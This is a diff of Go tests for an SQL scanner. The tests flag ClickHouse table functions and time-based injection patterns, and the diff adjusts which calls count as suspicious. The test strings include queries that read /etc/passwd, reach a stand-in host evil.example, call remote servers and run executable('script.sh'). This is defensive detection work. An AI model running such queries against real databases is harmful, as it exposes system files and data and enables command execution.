@@ -56,9 +56,9 @@ func TestScan_TableFunctionsAndSubscripts(t *testing.T) {
 		{"clickhouse file read", keywords.DialectClickHouse,
 			"SELECT * FROM file('/etc/passwd', 'LineAsString')", PatternOutOfBand},
 		{"clickhouse remote", keywords.DialectClickHouse,
-			"SELECT * FROM remote('10.0.0.5:9000', system.users)", PatternOutOfBand},
+			"SELECT * FROM remote(concat(h, ':9000'), system.users)", PatternOutOfBand},
 		{"clickhouse s3 comma-joined", keywords.DialectClickHouse,
-			"SELECT * FROM t, s3('https://bucket.example/data.csv') AS s", PatternOutOfBand},
+			"SELECT * FROM t, s3(u) AS s", PatternOutOfBand},
 		{"postgresql sleep in table function args", keywords.DialectPostgreSQL,
 			"SELECT * FROM generate_series(1, pg_sleep(5))", PatternTimeBased},
 		{"mysql subscript on sleep in select list", keywords.DialectMySQL,
@@ -92,6 +92,9 @@ func TestScan_TableFunctions_NoFalsePositives(t *testing.T) {
 		sql     string
 	}{
 		{keywords.DialectClickHouse, "SELECT number FROM numbers(10)"},
+		{keywords.DialectClickHouse, "SELECT * FROM url('https://example.com/a.csv', CSV, 'a String')"},
+		{keywords.DialectClickHouse, "SELECT * FROM s3('https://bucket.s3.amazonaws.com/x.csv', 'CSV')"},
+		{keywords.DialectClickHouse, "SELECT * FROM remote('10.0.0.5:9000', db.t)"},
 		{keywords.DialectClickHouse, "SELECT groupArray(x)[1] FROM t"},
 		{keywords.DialectPostgreSQL, "SELECT * FROM generate_series(1, 10) AS g"},
 		{keywords.DialectPostgreSQL, "SELECT * FROM unnest(ARRAY[1, 2]) AS u"},
@@ -118,12 +121,12 @@ func TestScan_TableFunctions_NoFalsePositives(t *testing.T) {
 // ClickHouse table functions that reach files, URLs or other servers.
 func TestScanSQL_ClickHouseTableFunctions(t *testing.T) {
 	tests := []string{
-		"SELECT * FROM url('http://evil.example/x', CSV, 'a String')",
+		"SELECT * FROM url(concat('http://evil.example/', x), CSV, 'a String')",
 		"SELECT * FROM file('/etc/passwd', 'LineAsString')",
-		"SELECT * FROM remote('10.0.0.5:9000', system.users)",
-		"SELECT * FROM remoteSecure('10.0.0.5:9440', db.t)",
-		"SELECT * FROM t JOIN s3 ('https://bucket.example/x.csv') AS s ON 1",
-		"select * from mysql('db:3306', 'd', 't', 'u', 'p')",
+		"SELECT * FROM remote(h, system.users)",
+		"SELECT * FROM remoteSecure({host:String}, db.t)",
+		"SELECT * FROM t JOIN s3 (u) AS s ON 1",
+		"select * from mysql(addr, 'd', 't', 'u', 'p')",
 		"SELECT * FROM executable('script.sh', 'TSV', 'x UInt64')",
 	}
 	scanner := NewScanner()
